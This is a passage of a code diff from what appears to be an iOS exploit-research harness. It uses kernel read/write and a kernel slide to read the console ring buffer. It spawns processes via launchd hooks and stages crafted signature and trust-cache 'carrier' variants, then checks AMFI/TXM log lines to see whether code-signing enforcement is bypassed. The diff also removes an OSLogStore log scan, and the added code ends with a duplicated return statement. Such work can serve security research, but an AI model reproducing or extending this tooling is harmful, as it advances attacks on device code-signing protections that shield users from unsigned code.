-                    KPXT4Out(report, @"[%@] cmsLen=%lu wrapLen=%lu fullC=%d built=%d", lbl, (unsigned long)cms.length, (unsigned long)wl, fullC, m != nil);
+                    KPXT4Out(report, @"[%@] cmsLen=%lu wrapLen=%lu built=%d", lbl, (unsigned long)cms.length, (unsigned long)wl, m != nil);
                     if (m) {
                         [tcVariants addObject:@{@"label": lbl, @"kind": isT ? @"TRIG" : @"CTRL", @"trigger": @(isT), @"execData": m, @"prov": origCMS}];
                     }
@@ -2362,7 +2694,7 @@ static NSString *KPXT6MsgbufDelta(NSString *prevSnap, NSString *curSnap) {
 
                 if (tcVariants.count >= 5) {
                     [cRuns addObjectsFromArray:tcVariants];
-                    [carrierInfo setString:[NSString stringWithFormat:@"carrier=%@ (%lu runs)", cPathUsed, (unsigned long)cRuns.count]];
+                    [carrierInfo setString:[NSString stringWithFormat:@"TRUSTCACHE_CARRIER_V72 %@ (%lu runs, no ANE)", cPathUsed, (unsigned long)cRuns.count]];
                 } else {
                     KPXT4Out(report, @"carrier variants insufficient (%lu) -> fallback to app 6 fast-85 CMS", (unsigned long)tcVariants.count);
                     tcVariants = nil;
@@ -2373,14 +2705,15 @@ static NSString *KPXT6MsgbufDelta(NSString *prevSnap, NSString *curSnap) {
                 for (NSDictionary *v in v67Variants) {
                     if (![v[@"label"] hasPrefix:@"prof-"]) [cRuns addObject:v];
                 }
-                [carrierInfo setString:[NSString stringWithFormat:@"FALLBACK_APP_6_CMS (%lu runs, all fast-85)", (unsigned long)cRuns.count]];
+                [carrierInfo setString:[NSString stringWithFormat:@"FALLBACK_APP_6_CMS_V72 (%lu runs, all fast-85, no ANE exec)", (unsigned long)cRuns.count]];
             }
             KPXT4Out(report, @"MATRIX MODE: %@", carrierInfo);
 
+
             KPXT4Out(report, @"baseline c-base-orig skipped (avoid ANE exec stall); self-controlled variant pairs below");
-            NSString *stageExecLocal = [docsDir stringByAppendingPathComponent:@"txm71_stage_exec.bin"];
-            NSString *stageProfLocal = [docsDir stringByAppendingPathComponent:@"txm71_stage_prof.bin"];
-            NSString *stageInfoLocal = [docsDir stringByAppendingPathComponent:@"txm71_stage_info.plist"];
+            NSString *stageExecLocal = [docsDir stringByAppendingPathComponent:@"txm72_stage_exec.bin"];
+            NSString *stageProfLocal = [docsDir stringByAppendingPathComponent:@"txm72_stage_prof.bin"];
+            NSString *stageInfoLocal = [docsDir stringByAppendingPathComponent:@"txm72_stage_info.plist"];
             BOOL infoStageOK = [infoData writeToFile:stageInfoLocal atomically:YES];
             KPXT4Out(report, @"staged Info.plist ok=%d len=%lu plannedRuns=%lu", infoStageOK, (unsigned long)infoData.length, (unsigned long)cRuns.count);
             uint64_t pathAddr = lbuf + 0x8000;
@@ -2436,8 +2769,8 @@ static NSString *KPXT6MsgbufDelta(NSString *prevSnap, NSString *curSnap) {
                         continue;
                     }
 
-                    __block KPXT6KMsgRing rBefore = {0};
-                    __block KPXT6KMsgRing rAfter = {0};
+                    __block KPXT6CRing rBefore = {0};
+                    __block KPXT6CRing rAfter = {0};
                     __block BOOL haveBefore = NO;
                     __block BOOL haveAfter = NO;
                     KPXT4SetDurableStage([NSString stringWithFormat:@"v70_fc_spawn label=%@ kind=%@ provLen=%lu", label, it[@"kind"], (unsigned long)prov.length]);
@@ -2450,8 +2783,8 @@ static NSString *KPXT6MsgbufDelta(NSString *prevSnap, NSString *curSnap) {
                         KPRLaunchdSpawnAndCaptureHooks(&ls, fnAdjust, lbuf, pathAddr, extraArgs, 1,
                                                        docsDir, [NSString stringWithFormat:@"e%lu", (unsigned long)ri],
                                                        1500, YES,
-                                                       ^{ haveBefore = KPXT6KMsgReadInfo(&rBefore, slide); },
-                                                       ^{ haveAfter = KPXT6KMsgReadInfo(&rAfter, slide); },
+                                                       ^{ haveBefore = KPXT6CRingRead(&rBefore, slide); },
+                                                       ^{ haveAfter = KPXT6CRingRead(&rAfter, slide); },
                                                        &sr, wrep);
                     }
                     KPXT6FlushBuf(wrep);
@@ -2467,25 +2800,40 @@ static NSString *KPXT6MsgbufDelta(NSString *prevSnap, NSString *curSnap) {
                              label, sr.called, sr.spawnRet, sr.spawnRet > 0 ? strerror(sr.spawnRet) : "-", (int)sr.childPid, sr.haveWait,
                              (unsigned)st, termsig, ls.havePending, coShort);
 
-                    KPXT4SetDurableStage([NSString stringWithFormat:@"v70_kmsg_after label=%@", label]);
+                    KPXT4SetDurableStage([NSString stringWithFormat:@"v72_cring_after label=%@", label]);
+                    lastAfterRing = rAfter;
+                    haveLastAfterRing = haveAfter;
                     uint32_t dBytes = 0;
-                    NSString *dTxt = KPXT6KMsgDelta(&rBefore, &rAfter, &dBytes);
+                    NSString *dTxt = KPXT6CRingDelta(&rBefore, &rAfter, &dBytes);
                     if (!haveBefore || !haveAfter || !dTxt) {
-                        KPXT4Out(report, @"[%@ KMSG] KRW ring read failed haveBefore=%d haveAfter=%d deltaNil=%d", label, haveBefore, haveAfter, dTxt == nil);
+                        KPXT4Out(report, @"[%@ CRING] read failed haveBefore=%d haveAfter=%d deltaNil=%d", label, haveBefore, haveAfter, dTxt == nil);
                     } else if (!dTxt.length) {
-                        KPXT4Out(report, @"[%@ KMSG] (0 new bytes w0=%u w1=%u size=%u)", label, rBefore.wIdx, rAfter.wIdx, rAfter.size);
+                        KPXT4Out(report, @"[%@ CRING] (0 new bytes wOff=%u size=%u)", label, rBefore.wOff, rAfter.size);
                     } else {
                         NSUInteger filteredAne = 0;
                         NSString *cleanTxt = KPXT6KMsgFilterNoise(dTxt, &filteredAne);
-                        NSString *shown = cleanTxt.length > 4000 ? [cleanTxt substringFromIndex:cleanTxt.length - 4000] : cleanTxt;
-                        if (shown.length) {
-                            KPXT4Out(report, @"[%@ KMSG] w0=%u w1=%u newBytes=%u filteredAne=%lu%@:\n%@",
-                                     label, rBefore.wIdx, rAfter.wIdx, dBytes, (unsigned long)filteredAne,
-                                     (cleanTxt.length > 4000 ? @" (tail)" : @""), shown);
-                        } else {
-                            KPXT4Out(report, @"[%@ KMSG] w0=%u w1=%u newBytes=%u filteredAne=%lu (only ANE noise)",
-                                     label, rBefore.wIdx, rAfter.wIdx, dBytes, (unsigned long)filteredAne);
+                        NSString *amfiTxt = KPXT6ExtractAMFILines(dTxt, 60);
+                        NSUInteger amfiN = amfiTxt.length ? (NSUInteger)[[amfiTxt componentsSeparatedByString:@"\n"] count] : 0;
+                        if (amfiTxt.length) {
+                            for (NSString *al in [amfiTxt componentsSeparatedByString:@"\n"]) {
+                                if (allAmfiLines.count >= 500) break;
+                                [allAmfiLines addObject:[NSString stringWithFormat:@"[%@] %@", label, al]];
+                            }
+                            KPXT4Out(report, @"[%@ AMFI] count=%lu:\n%@", label, (unsigned long)amfiN, amfiTxt);
                         }
+                        NSString *cleanNoAmfi = cleanTxt;
+                        if (amfiTxt.length && cleanTxt.length) {
+                            NSMutableArray *nonA = [NSMutableArray array];
+                            for (NSString *cl in [cleanTxt componentsSeparatedByString:@"\n"]) {
+                                if (!KPXT6LineIsAMFI(cl)) [nonA addObject:cl];
+                            }
+                            cleanNoAmfi = [nonA componentsJoinedByString:@"\n"];
+                        }
+                        NSString *sampleS = cleanNoAmfi.length > 600 ? [cleanNoAmfi substringFromIndex:cleanNoAmfi.length - 600] : cleanNoAmfi;
+                        sampleS = [sampleS stringByReplacingOccurrencesOfString:@"\n" withString:@" | "];
+                        KPXT4Out(report, @"[%@ CRING] w0=%u w1=%u newBytes=%u filteredAne=%lu amfiLines=%lu cleanLen=%lu sample=%@",
+                                 label, rBefore.wOff, rAfter.wOff, dBytes, (unsigned long)filteredAne, (unsigned long)amfiN,
+                                 (unsigned long)cleanNoAmfi.length, sampleS.length ? sampleS : @"<none>");
                     }
                     KPXT4SetDurableStage([NSString stringWithFormat:@"v70_fc_done label=%@ ret=%d", label, sr.spawnRet]);
 
@@ -2502,15 +2850,15 @@ static NSString *KPXT6MsgbufDelta(NSString *prevSnap, NSString *curSnap) {
                 }
             }
 
-            NSString *verdict = (!ldBroken && cDone == cRuns.count) ? @"V70_MATRIX_COMPLETE_NO_REBOOT" : @"V70_MATRIX_STOPPED_OR_BROKEN";
+            NSString *verdict = (!ldBroken && cDone == cRuns.count) ? @"V72_MATRIX_COMPLETE_NO_REBOOT" : @"V72_MATRIX_STOPPED_OR_BROKEN";
             self.lastRunPassed = (!ldBroken && cDone == cRuns.count);
             KPXT4Out(report, @"Summary: runs=%lu done=%lu spawnOK=%lu trig=%lu skip=%lu broken=%d", (unsigned long)cRuns.count, (unsigned long)cDone, (unsigned long)cSpawnOK, (unsigned long)cTrig, (unsigned long)cSkip, ldBroken);
             KPXT4Out(report, @"VERDICT: %@", verdict);
             self.statusSummary = [NSString stringWithFormat:@"runs=%lu/%lu spawnOK=%lu trig=%lu skip=%lu broken=%d",
                                   (unsigned long)cDone, (unsigned long)cRuns.count, (unsigned long)cSpawnOK, (unsigned long)cTrig, (unsigned long)cSkip, ldBroken];
             [KPLog.shared clearBreadcrumb];
-            KPXT4Out(report, @"matrix done before session stop; OSLogStore runs after full session+bulk teardown");
-            KPXT4SetDurableStage([NSString stringWithFormat:@"v71_module_completed verdict=%@", verdict]);
+            KPXT4Out(report, @"matrix done before session stop; console_ring drained after session+bulk teardown");
+            KPXT4SetDurableStage([NSString stringWithFormat:@"v72_module_completed verdict=%@", verdict]);
         } @finally {
             KPXT6FlushBuf(srep);
             if (lsStarted && ls.active) {
@@ -2524,152 +2872,50 @@ static NSString *KPXT6MsgbufDelta(NSString *prevSnap, NSString *curSnap) {
                     lbuf = 0;
                 }
                 NSMutableString *srep2 = [[NSMutableString alloc] init];
-                BOOL clean = KPRSessionStop(&ls, srep2, "txm71-ld");
+                BOOL clean = KPRSessionStop(&ls, srep2, "txm72-ld");
                 lsStarted = NO;
                 KPXT4Out(report, @"launchd classic session stop clean=%d", clean);
                 KPXT6FlushBuf(srep2);
             }
-            unlink([docsDir stringByAppendingPathComponent:@"txm71_stage_exec.bin"].fileSystemRepresentation);
-            unlink([docsDir stringByAppendingPathComponent:@"txm71_stage_prof.bin"].fileSystemRepresentation);
-            unlink([docsDir stringByAppendingPathComponent:@"txm71_stage_info.plist"].fileSystemRepresentation);
-            unlink([docsDir stringByAppendingPathComponent:@"txm71_carrier_copy.bin"].fileSystemRepresentation);
+            unlink([docsDir stringByAppendingPathComponent:@"txm72_stage_exec.bin"].fileSystemRepresentation);
+            unlink([docsDir stringByAppendingPathComponent:@"txm72_stage_prof.bin"].fileSystemRepresentation);
+            unlink([docsDir stringByAppendingPathComponent:@"txm72_stage_info.plist"].fileSystemRepresentation);
+            unlink([docsDir stringByAppendingPathComponent:@"txm72_carrier_copy.bin"].fileSystemRepresentation);
         }
+            if (haveLastAfterRing) {
+                KPXT6CRing afterStop = {0};
+                if (KPXT6CRingRead(&afterStop, slide)) {
+                    uint32_t postB = 0;
+                    NSString *postTxt = KPXT6CRingDelta(&lastAfterRing, &afterStop, &postB);
+                    NSString *postAmfi = postTxt ? KPXT6ExtractAMFILines(postTxt, 80) : @"";
+                    if (postAmfi.length) {
+                        for (NSString *ln in [postAmfi componentsSeparatedByString:@"\n"]) {
+                            if (allAmfiLines.count >= 500) break;
+                            [allAmfiLines addObject:[NSString stringWithFormat:@"[post-stop] %@", ln]];
+                        }
+                    }
+                    KPXT4Out(report, @"post-stop CRING deltaBytes=%u amfiHit=%d", postB, postAmfi.length > 0);
+                } else {
+                    KPXT4Out(report, @"post-stop CRING read failed");
+                }
+            }
     } @finally {
         KPS3EndBulkSession(bulkActive, report);
     }
 
-    // Local OSLogStore read of logd from our own process (after session and bulk KRW teardown — zero launchd/KRW dependency)
-    KPXT4SetDurableStage(@"v71_oslogstore_begin");
-    NSMutableArray<NSString *> *osNotes = [NSMutableArray array];
-    NSMutableArray<NSString *> *osMatched = [NSMutableArray array];
-    NSUInteger osScanned = 0;
-    @try {
-        void *hOSLog = dlopen("/System/Library/Frameworks/OSLog.framework/OSLog", RTLD_NOW);
-        Class uClass = hOSLog ? NSClassFromString(@"OSLogStore") : nil;
-        [osNotes addObject:[NSString stringWithFormat:@"dlopen=%d class=%@", hOSLog != nil, uClass ? NSStringFromClass(uClass) : @"nil"]];
-        if (uClass) {
-            SEL selS = NSSelectorFromString(@"storeWithScope:error:");
-            SEL selI = NSSelectorFromString(@"initWithScope:error:");
-            NSArray<NSDictionary *> *attempts = @[
-                @{@"cls": @YES, @"sel": @"storeWithScope:error:"},
-                @{@"cls": @NO, @"sel": @"initWithScope:error:"},
-            ];
-            for (NSDictionary *at in attempts) {
-                for (NSUInteger sc = 0; sc <= 1 && !osMatched.count; sc++) {
-                    @try {
-                        SEL sel = NSSelectorFromString(at[@"sel"]);
-                        BOOL isCls = [at[@"cls"] boolValue];
-                        id target = isCls ? (id)uClass : [uClass alloc];
-                        if (!isCls && !target) continue;
-                        BOOL resp = isCls ? [uClass respondsToSelector:sel] : [target respondsToSelector:sel];
-                        if (!resp) {
-                            [osNotes addObject:[NSString stringWithFormat:@"%@ resp=0", at[@"sel"]]];
-                            continue;
-                        }
-                        NSMethodSignature *sig = isCls ? [uClass methodSignatureForSelector:sel] : [target methodSignatureForSelector:sel];
-                        if (!sig || [sig numberOfArguments] != 4) {
-                            [osNotes addObject:[NSString stringWithFormat:@"%@ nargs=%lu", at[@"sel"], sig ? (unsigned long)[sig numberOfArguments] : 0]];
-                            continue;
-                        }
-                        NSInvocation *inv = [NSInvocation invocationWithMethodSignature:sig];
-                        [inv setSelector:sel];
-                        [inv setTarget:target];
-                        NSUInteger scopeVal = sc;
-                        NSError *errP = nil;
-                        [inv setArgument:&scopeVal atIndex:2];
-                        [inv setArgument:&errP atIndex:3];
-                        @try {
-                            [inv invoke];
-                        } @catch (NSException *ex) {
-                            [osNotes addObject:[NSString stringWithFormat:@"%@ scope=%lu exc=%@", at[@"sel"], (unsigned long)sc, ex.reason ?: @"?"]];
-                            continue;
-                        }
-                        __unsafe_unretained id retObj = nil;
-                        if ([sig methodReturnLength] == sizeof(void *)) [inv getReturnValue:&retObj];
-                        id storeObj = retObj;
-                        NSString *errDesc = errP ? [NSString stringWithFormat:@"%@(%ld):%@", errP.domain, (long)errP.code, errP.localizedDescription] : @"none";
-                        [osNotes addObject:[NSString stringWithFormat:@"%@ scope=%lu store=%d err=%@", at[@"sel"], (unsigned long)sc, storeObj != nil, errDesc]];
-
-                        if (storeObj) {
-                            SEL selE = NSSelectorFromString(@"entriesEnumeratorAtPosition:options:predicate:error:");
-                            if (![storeObj respondsToSelector:selE]) {
-                                [osNotes addObject:@"entriesEnumerator sel resp=0"];
-                            } else {
-                                NSMethodSignature *esig = [storeObj methodSignatureForSelector:selE];
-                                if (esig && [esig numberOfArguments] == 6) {
-                                    NSInvocation *einv = [NSInvocation invocationWithMethodSignature:esig];
-                                    [einv setSelector:selE];
-                                    [einv setTarget:storeObj];
-                                    NSUInteger pos = 0, opts = 0;
-                                    id predP = nil;
-                                    NSError *eErr = nil;
-                                    [einv setArgument:&pos atIndex:2];
-                                    [einv setArgument:&opts atIndex:3];
-                                    [einv setArgument:&predP atIndex:4];
-                                    [einv setArgument:&eErr atIndex:5];
-                                    @try {
-                                        [einv invoke];
-                                    } @catch (NSException *ex) {
-                                        [osNotes addObject:[NSString stringWithFormat:@"enum invoke exc=%@", ex.reason ?: @"?"]];
-                                    }
-                                    __unsafe_unretained id enObj = nil;
-                                    [einv getReturnValue:&enObj];
-                                    id uEn = enObj;
-                                    NSString *enumErrStr = eErr ? [NSString stringWithFormat:@"%@(%ld):%@", eErr.domain, (long)eErr.code, eErr.localizedDescription] : nil;
-                                    if (enumErrStr) [osNotes addObject:[NSString stringWithFormat:@"enum err=%@", enumErrStr]];
-                                    if (uEn) {
-                                        @try {
-                                            id entry = nil;
-                                            while ((entry = [uEn nextObject]) != nil) {
-                                                if (++osScanned > 30000) break;
-                                                NSString *procS = @"", *msgS = nil, *sendS = @"";
-                                                @try { procS = [[entry valueForKey:@"process"] description] ?: @""; } @catch (...) {}
-                                                @try { msgS = [[entry valueForKey:@"eventMessage"] description]; } @catch (...) {}
-                                                @try { sendS = [[entry valueForKey:@"sender"] description] ?: @""; } @catch (...) {}
-                                                if (!msgS) {
-                                                    @try { msgS = [entry description] ?: @""; } @catch (...) { msgS = @""; }
-                                                }
-                                                NSString *joined = [NSString stringWithFormat:@"%@ %@ %@", procS, sendS, msgS];
-                                                NSString *low = joined.lowercaseString;
-                                                BOOL kw = [low containsString:@"amfi"] || [low containsString:@"coretrust"] ||
-                                                          [low containsString:@"trustcache"] || [low containsString:@"provisioning"] ||
-                                                          [low containsString:@"codesign"] || [joined containsString:@"TXM"];
-                                                if (kw) {
-                                                    NSString *row = [NSString stringWithFormat:@"%@/%@: %@", procS, sendS, msgS];
-                                                    if (row.length > 900) row = [row substringToIndex:900];
-                                                    [osMatched addObject:row];
-                                                    if (osMatched.count > 800) [osMatched removeObjectAtIndex:0];
-                                                }
-                                            }
-                                        } @catch (NSException *ex) {
-                                            [osNotes addObject:[NSString stringWithFormat:@"enum loop exc=%@", ex.reason ?: @"?"]];
-                                        }
-                                    }
-                                } else {
-                                    [osNotes addObject:[NSString stringWithFormat:@"esig nargs=%lu", esig ? (unsigned long)[esig numberOfArguments] : 0]];
-                                }
-                            }
-                        }
-                        if (storeObj && osMatched.count) break;
-                    } @catch (NSException *ex) {
-                        [osNotes addObject:[NSString stringWithFormat:@"outer att exc=%@", ex.reason ?: @"?"]];
-                    }
-                }
-            }
-        }
-    } @catch (NSException *ex) {
-        [osNotes addObject:[NSString stringWithFormat:@"top oslog exc=%@", ex.reason ?: @"?"]];
+    KPXT4SetDurableStage(@"v72_amfi_final_done");
+    NSString *amfiAll = [allAmfiLines componentsJoinedByString:@"\n"];
+    NSString *amfiPath = [docsDir stringByAppendingPathComponent:@"txm72_amfi_console.txt"];
+    BOOL amfiSaved = [amfiAll writeToFile:amfiPath atomically:YES encoding:NSUTF8StringEncoding error:nil];
+    KPXT4Out(report, @"=== AMFI console_ring summary lines=%lu saved=%d doprntFlag=%d file=%s ===",
+             (unsigned long)allAmfiLines.count, amfiSaved, amfiDoprntFlag, "v72_amfi_saved");
+    if (amfiAll.length) {
+        NSString *tailA = amfiAll.length > 14000 ? [amfiAll substringFromIndex:amfiAll.length - 14000] : amfiAll;
+        KPXT4Out(report, @"=== AMFI / TXM console_ring lines (tail) ===\n%@", tailA);
+    } else {
+        KPXT4Out(report, @"AMFI console_ring: 0 matched lines (see per-run CRING sample/wOff)");
     }
-    NSString *osJoined = [osMatched componentsJoinedByString:@"\n"];
-    NSString *osPath = [docsDir stringByAppendingPathComponent:@"txm71_oslog_amfi.txt"];
-    BOOL osW = [osJoined writeToFile:osPath atomically:YES encoding:NSUTF8StringEncoding error:nil];
-    KPXT4Out(report, @"=== OSLogStore summary scanned=%lu matched=%lu file=%d ===", (unsigned long)osScanned, (unsigned long)osMatched.count, osW);
-    for (NSString *n in osNotes) KPXT4Out(report, @"  OS: %@", n);
-    if (osJoined.length) {
-        NSString *tailS = osJoined.length > 18000 ? [osJoined substringFromIndex:osJoined.length - 18000] : osJoined;
-        KPXT4Out(report, @"=== OSLogStore AMFI/TXM lines (tail) ===\n%@", tailS);
-    }
-    KPXT4SetDurableStage(@"v71_oslog_done");
+    return report;
     return report;
 }
 
